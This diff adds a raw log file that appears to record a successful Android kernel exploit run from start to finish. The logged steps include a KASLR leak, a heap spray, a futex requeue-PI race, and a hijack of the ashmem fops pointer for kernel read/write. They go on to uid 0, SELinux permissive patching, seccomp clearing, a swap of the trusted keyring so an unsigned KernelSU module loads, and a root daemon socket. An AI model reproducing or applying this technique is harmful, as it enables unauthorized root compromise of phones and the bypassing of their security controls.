@@ -1,0 +1,72 @@
+[     0.000] ==== stage5 start ==== uid=2000 pid=7608 log=/data/local/tmp/stage34.log
+[     0.412] [*] slide round 0: text=230 raw=230
+[     0.473] [*] slide: matched=230 valid=230 cand=1d66c00000 score=230 kok=225 kbad=0
+[     0.474] [+] KASLR slide=1d66c00000 image_text=ffffff9d6ec80000 ashmem_misc.fops=ffffff9d71ae5978
+[     0.475] [*] stamp aux ready: nullfd=400 epfd=401 efd=402
+[     0.475] [*] prepare_kernel_page: mm_objs_per_slab=34
+[     0.699] [*] cloned prepare=1088 spray=204 (memfds pinned)
+[     0.722] [*] cloned pre=33 leak=8943 post=34 (clone ok=1359 fail=0)
+[     0.727] [*] memfd check prepare: bad=0
+[     0.728] [*] memfd check spray: bad=0
+[     0.729] [*] memfd check pre: bad=0
+[     0.729] [*] memfd check post: bad=0
+[     8.223] [*] children killed, memfds pinned: pre=33 leak=1 post=34
+[     8.225] [*] collisions found (8), bruteforcing...
+[    10.327] [+] leaked mm_struct=ffffffd33153a580 base=ffffffd331538000 obj=10
+[    10.330] [*] payload_base=ffffffd331537180 fake_lock=ffffffd3315384d0 fake_w0=ffffffd3315393a0 fake_task=ffffffd33153a380 fake_fops=ffffffd331538180 target=ffffff9d71ae5978
+[    10.459] [*] order3 absorb: pairs=1366 skbs=4098 pages=8196
+[    10.463] [*] reclaim sends=80 (interleaved; payload page ffffffd331538000)
+[    10.535] [*] stamp fds ready: fast=/dev/null 59 fds, slow=epoll 192 fds (nullfd=400 epfd=401 efd=402)
+[    10.739] [*] pre-requeue: wait=00000000 target=00001dbf chain=80001dc0
+[    10.741] [*] first CMP_REQUEUE_PI ret=-1 errno=35 (期望 -1/35 EDEADLK)
+[    10.838] [*] owner: UNLOCK_PI(target) ret=0 errno=110
+[    10.840] [*] owner_released=1
+[    10.891] [*] second CMP_REQUEUE_PI cmp=0 ret=1 errno=0 (期望 1)
+[    10.893] [*] WRPI ret=0 errno=0 stamp_ready=1 failed=0 waiter_tid=7616
+[    10.893] [*] pselect ret=174 errno=0 res_in=[ffffffd3315384d0 0000000001010182 ...] expect=[ffffffd3315384d0 0000000001010182] ok=1
+[    10.893] [*] getattr(before): ret=0 errno=0 policy=0 nice=0 prio=0
+[    10.894] [*] phase lock: got=1 seq=16 window=[2,12]us cntfrq=1920000 spin=0
+[    10.895] [*] sched_setattr(nice 0->1) ret=0 errno=0
+[    10.895] [*] getattr(after): ret=0 errno=0 policy=0 nice=1
+[    10.917] [*] pi_cleanup_self done (dangling pi_blocked_on nulled)
+[    10.918] [*] stamp loops=19 clean_done=1
+[    10.918] [*] hijack: open(/dev/ashmem) fd=9 errno=0
+[    10.919] [*] kread(linux_banner) ret=40 errno=0 str='Linux version 4.14.116 (android@'
+[    10.919] [*] kread(ashmem_misc.fops slot) ret=8 errno=0 value=ffffffd331538180 expect=ffffffd331538180 -> HIJACKED
+[    10.920] [*] restore ashmem_misc.fops: kwrite=8 errno=0 kread=8 value=ffffff9d70bcad68 RESTORED
+[    10.921] [*] kwrite self-test perf_event_paranoid: read=4/3(e0) write=4(e0) readback=4/3(e0)
+[    10.921] [*] init_cred kread=160 usage=4 uid=0 cap_permitted=0000007fffffffff security=ffffffd1f1086280 user_ns=ffffff9d719bb050
+[    10.923] [*] v10: uid=0 euid=0 gid=0 egid=0
+[    10.925] [*] v10: proof open=13(e0) stat=0 uid=2000
+[    10.925] [*] v10: setresuid ret=0 errno=0 -> uid=0
+[    10.926] [*] v10: proof2 open=13 errno=0
+[    10.927] [*] v11: after setresuid cred=ffffffd287ecbe40 (read=8) uid=0
+[    10.927] [*] v14: clear securebits(cred+0x24): write=4 readback=0x0 rd=4
+[    10.928] [*] v11: policydb.permissive_map before node=0000000000000000 highbit=0 protect=1 (rd=8/e0,4/e0)
+[    10.928] [*] v11: fake ebitmap nodes @ffffffd33153c180 write=512 errno=0 (types 0..3071)
+[    10.929] [*] v11: write node=8(e0) hi=4(e0) -> readback node=ffffffd33153c180(8/e0) hi=3136(4/e0) PERM_ARMED
+[    10.979] [*] v14: avc flags patch: kread=4096 chains=291 nodes=503 patched=503 bad=0
+[    10.991] [*] v11 test selinux/policy: open=13(e0) read=16(e0) magic=8cff7cf9 08000000
+[    10.993] [*] v11 test modprobe: open=13(e0) read=15(e0) str='/sbin/modprobe
+'
+[    10.993] [*] v11 test core_pattern(O_WRONLY,不写): open=13(e0)
+[    10.994] [*] v11 test /dev/kmsg: open=13(e0) read=-1(e22)
+[    10.994] [*] v11 test kallsyms: open=13(e0) read=95(e0) first='0000000000000000 t _head
+0000000000000000 T _tex'
+[    10.994] [*] v11: uid=0 euid=0 gid=0 egid=0
+[    10.995] [*] v12: chmod(/data/local/tmp,0777)=0 errno=0
+[    11.056] [*] v12 fork child=11090 wait=11090 status=0 exited=1 exitcode=0 sig=0
+[    11.058] [*] v16: seccomp clear: flags=0000000000000000->0000000000000000 mode=0->0
+[    11.058] [*] v15: root daemon pid=11095 socket=/data/local/tmp/noh_root.sock errno=0
+[    11.059] [*] ksu: cert=770 bytes ko=298946 bytes
+[    11.059] [*] ksu: join_session_keyring -> 170155534 errno=0
+[    11.062] [*] ksu: add_key(asymmetric) -> 128720480 errno=0
+[    11.062] [*] ksu: task=ffffffd2ea392100 cred=ffffffd331aeb480 session_keyring=ffffffd9c69af500
+[    11.062] [*] ksu: builtin_trusted_keys orig=ffffffd9d0709f00
+[    11.063] [*] ksu: builtin_trusted_keys <- ffffffd9c69af500 readback=ffffffd9c69af500 SWAPPED
+[    11.121] [*] ksu: init_module ret=0 errno=0
+[    11.122] [*] ksu: builtin_trusted_keys restore=ffffffd9d0709f00 readback=ffffffd9d0709f00 RESTORED
+[    11.122] [*] ksu: /proc/modules: kernelsu_noh 86016 0 - Live 0x0000000000000000 (O)
+[    11.122] [+] NOH_KSU_LOADED module=kernelsu_noh
+[    11.123] [+] NOH_ROOT_READY socket=/data/local/tmp/noh_root.sock
+[    11.123] [+] v11: done; keeping process alive (pid=0, payload page + hfd held)
